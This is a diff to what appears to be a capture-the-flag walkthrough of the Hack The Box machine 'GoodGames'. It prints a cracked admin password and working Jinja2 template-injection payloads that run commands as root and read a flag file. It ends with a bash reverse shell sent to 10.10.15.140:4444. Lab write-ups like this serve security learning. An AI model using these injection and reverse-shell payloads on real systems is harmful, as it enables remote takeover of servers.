@@ -54,21 +54,33 @@ The hash is MD5. Cracking it yields: `superadministrator`.
 
 Logging in as `admin@goodgames.htb:superadministrator` redirects to a second application at `internal-administration.goodgames.htb`. The profile settings form reflects the `name` field directly into a Jinja2 template without sanitization.
 
-Detecting the injection:
+**Detection:**
 
-```
-name={{7*7}}
-→ 49
-```
+```http
+POST /settings HTTP/1.1
+Host: internal-administration.goodgames.htb
+Content-Type: application/x-www-form-urlencoded
+Cookie: session=<SESSION>
 
-Confirming RCE:
-
-```
-name={{ self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read() }}
-→ root
+name=%7B%7B7*7%7D%7D
 ```
 
-The internal application runs as `root` inside a Docker container. Reverse shell via SSTI:
+Response renders `49` in place of the name field — Jinja2 expression evaluated.
+
+**RCE confirmation:**
+
+```
+{{ self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read() }}
+→ uid=0(root) gid=0(root) groups=0(root)
+```
+
+The internal application runs as `root` inside a Docker container. Reading the user flag directly:
+
+```
+{{ cycler.__init__.__globals__.os.popen('cat /home/augustus/user.txt').read() }}
+```
+
+**Reverse shell:**
 
 ```
 {{config.__class__.__init__.__globals__['os'].popen("bash -c 'bash -i >& /dev/tcp/10.10.15.140/4444 0>&1'").read()}}
